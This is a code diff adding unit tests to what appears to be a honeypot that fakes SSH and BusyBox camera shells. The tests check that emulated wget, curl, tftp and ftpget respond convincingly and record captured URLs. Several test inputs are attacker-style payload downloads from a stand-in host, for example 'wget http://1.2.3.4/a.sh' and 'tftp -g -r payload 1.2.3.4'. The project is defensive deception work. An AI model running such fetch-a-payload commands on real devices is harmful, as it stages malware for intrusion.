@@ -2,6 +2,7 @@
 // the finding it pins, so a regression says which probe would catch it.
 #include <arapuca/core/persona_state.hpp>
 #include <arapuca/ssh/shell.hpp>
+#include <arapuca/telnet/busybox.hpp>
 #include <arapuca/telnet/device.hpp>
 
 #include <gtest/gtest.h>
@@ -442,4 +443,145 @@ TEST(PersonaRound2, DevNumbersAndBytes) {
     result =
         deploy.execute("dd if=/dev/urandom of=/tmp/r bs=512 count=1 2>/dev/null; wc -c < /tmp/r");
     EXPECT_EQ("512\n", result.output) << result.error;
+}
+
+// wget/curl --help answers help and captures nothing; -P, -o and -i
+// do what they say; curl -w, -r and -I answer for real, and -I
+// captures no body.
+TEST(PersonaRound2, DownloadsHelpAndOptions) {
+    auto deploy = make("deploy");
+    auto result = deploy.execute("wget --help");
+    EXPECT_TRUE(contains(result.output, "Usage: wget")) << result.output << result.error;
+    EXPECT_TRUE(result.urls.empty());
+    result = deploy.execute("wget -h");
+    EXPECT_TRUE(contains(result.output, "Usage: wget")) << result.output << result.error;
+    EXPECT_TRUE(result.urls.empty());
+    result = deploy.execute("curl --help");
+    EXPECT_TRUE(contains(result.output, "Usage: curl")) << result.output << result.error;
+    EXPECT_TRUE(result.urls.empty());
+    result = deploy.execute("curl -h");
+    EXPECT_TRUE(contains(result.output, "Usage: curl")) << result.output << result.error;
+    EXPECT_TRUE(result.urls.empty());
+
+    deploy.execute("mkdir -p /tmp/dl");
+    result = deploy.execute("wget -q -P /tmp/dl http://1.2.3.4/a.sh");
+    ASSERT_EQ(1U, result.urls.size());
+    EXPECT_TRUE(contains(deploy.execute("ls /tmp/dl").output, "a.sh"));
+    result = deploy.execute("wget -o /tmp/w.log http://1.2.3.4/b.sh");
+    ASSERT_EQ(1U, result.urls.size());
+    EXPECT_EQ("", result.error) << result.error;
+    EXPECT_TRUE(contains(deploy.execute("cat /tmp/w.log").output, "Saving to:"));
+
+    deploy.execute("printf 'http://1.2.3.4/one.sh\\nhttp://1.2.3.4/two.sh\\n' > /tmp/urls.txt");
+    result = deploy.execute("wget -q -i /tmp/urls.txt");
+    ASSERT_EQ(2U, result.urls.size()) << result.error;
+    const std::string home = deploy.execute("ls").output;
+    EXPECT_TRUE(contains(home, "one.sh")) << home;
+    EXPECT_TRUE(contains(home, "two.sh")) << home;
+
+    result = deploy.execute(
+        "curl -s -o /dev/null -w '%{http_code} %{size_download} %{content_type} "
+        "%{url_effective}\\n' http://1.2.3.4/x.json");
+    EXPECT_TRUE(result.output.starts_with("200 ")) << result.output;
+    EXPECT_TRUE(contains(result.output, "application/json")) << result.output;
+    EXPECT_TRUE(contains(result.output, "http://1.2.3.4/x.json")) << result.output;
+    EXPECT_FALSE(contains(result.output, "%{")) << result.output;
+
+    EXPECT_EQ("10\n", deploy.execute("curl -s -r 0-9 http://1.2.3.4/x.txt | wc -c").output);
+    EXPECT_EQ("10\n", deploy.execute("curl -s -r -10 http://1.2.3.4/x.txt | wc -c").output);
+
+    result = deploy.execute("curl -I http://1.2.3.4/x.json");
+    EXPECT_TRUE(contains(result.output, "HTTP/1.1 200 OK")) << result.output;
+    EXPECT_TRUE(contains(result.output, "Server:")) << result.output;
+    EXPECT_TRUE(contains(result.output, "Date:")) << result.output;
+    EXPECT_TRUE(contains(result.output, "Content-Type: application/json")) << result.output;
+    EXPECT_TRUE(contains(result.output, "Content-Length:")) << result.output;
+    EXPECT_TRUE(contains(result.output, "ETag:")) << result.output;
+    EXPECT_TRUE(result.urls.empty()) << "HEAD must not capture a body";
+}
+
+// The staged body reads as its extension, not ELF for everything.
+TEST(PersonaRound2, DownloadBodyByExtension) {
+    auto deploy = make("deploy");
+    const auto body = [&deploy](const std::string& name) {
+        auto result = deploy.execute("wget -qO- http://1.2.3.4/" + name);
+        EXPECT_EQ(1U, result.urls.size()) << name;
+        return result.output;
+    };
+    EXPECT_TRUE(body("f.json").starts_with("{"));
+    EXPECT_TRUE(body("f.xml").starts_with("<?xml"));
+    EXPECT_TRUE(body("f.svg").starts_with("<svg") || contains(body("f.svg"), "<svg"));
+    EXPECT_FALSE(
+        body("f.js").starts_with("\x7f"
+                                 "ELF"));
+    EXPECT_TRUE(contains(body("f.js"), "function") || contains(body("f.js"), "var "));
+    EXPECT_FALSE(
+        body("f.css").starts_with("\x7f"
+                                  "ELF"));
+    EXPECT_TRUE(contains(body("f.css"), "{"));
+    EXPECT_TRUE(
+        body("f.png").starts_with("\x89"
+                                  "PNG"));
+    EXPECT_TRUE(body("f.jpg").starts_with("\xff\xd8\xff"));
+    EXPECT_TRUE(body("f.gif").starts_with("GIF8"));
+    EXPECT_TRUE(body("f.pdf").starts_with("%PDF"));
+    EXPECT_TRUE(body("f.zip").starts_with("PK\x03\x04"));
+    EXPECT_TRUE(body("f.gz").starts_with("\x1f\x8b"));
+    EXPECT_TRUE(body("f.bz2").starts_with("BZh"));
+    EXPECT_TRUE(
+        body("f.xz").starts_with("\xfd"
+                                 "7zXZ"));
+    const std::string tar = body("f.tar");
+    ASSERT_GT(tar.size(), 265U);
+    EXPECT_EQ("ustar", tar.substr(257, 5));
+    EXPECT_TRUE(contains(body("f.csv"), ","));
+    EXPECT_TRUE(
+        body("f.bin").starts_with("\x7f"
+                                  "ELF"));
+
+    auto result = deploy.execute("wget http://999.999.999.999/x.sh");
+    EXPECT_NE(0, result.status);
+    EXPECT_FALSE(contains(result.error, "Permission denied")) << result.error;
+    EXPECT_TRUE(contains(result.error, "unable to resolve") || contains(result.error, "Invalid") ||
+                contains(result.error, "invalid"))
+        << result.error;
+}
+
+// The camera: /dev/null is a sink, curl is an ARM build, tftp and
+// ftpget leave a body, and a bad address is not permission denied.
+TEST(PersonaRound2, CameraDownloads) {
+    ShellContext ctx;
+    ctx.persona = arapuca::ssh::Persona::Busybox;
+    ctx.cwd = "/";
+    ctx.hostname = "LocalHost";
+    ctx.local_port = 23;
+    ctx.client_address = "203.0.113.7";
+    ctx.client_port = 40000;
+    ctx.vfs = Vfs::from_file(std::string(ARAPUCA_CONFIG_DIR) + "/telnet_filesystem.yaml");
+    arapuca::telnet::start_device_session(ctx);
+    static const CommandRegistry kCamera = arapuca::telnet::busybox_registry();
+    Shell camera(kCamera, std::move(ctx));
+
+    auto result = camera.execute("wget -O /dev/null http://1.2.3.4/x.sh");
+    ASSERT_EQ(1U, result.urls.size()) << result.error;
+    EXPECT_EQ("0\n", camera.execute("wc -c < /dev/null").output);
+    EXPECT_EQ("", camera.execute("cat /dev/null").output);
+
+    result = camera.execute("curl --version");
+    EXPECT_FALSE(contains(result.output, "x86_64")) << result.output;
+    EXPECT_FALSE(contains(result.output, "Ubuntu")) << result.output;
+    EXPECT_TRUE(contains(result.output, "arm")) << result.output;
+
+    result = camera.execute("tftp -g -r payload 1.2.3.4");
+    ASSERT_EQ(1U, result.urls.size()) << result.error;
+    EXPECT_NE("0\n", camera.execute("wc -c < /payload").output);
+    result = camera.execute("ftpget 1.2.3.4 payload2");
+    ASSERT_EQ(1U, result.urls.size()) << result.error;
+    EXPECT_NE("0\n", camera.execute("wc -c < /payload2").output);
+
+    result = camera.execute("wget http://999.999.999.999/x.sh");
+    EXPECT_NE(0, result.status);
+    EXPECT_FALSE(contains(result.error, "Permission denied")) << result.error;
+    EXPECT_TRUE(contains(result.error + result.output, "bad address"))
+        << result.error << result.output;
 }
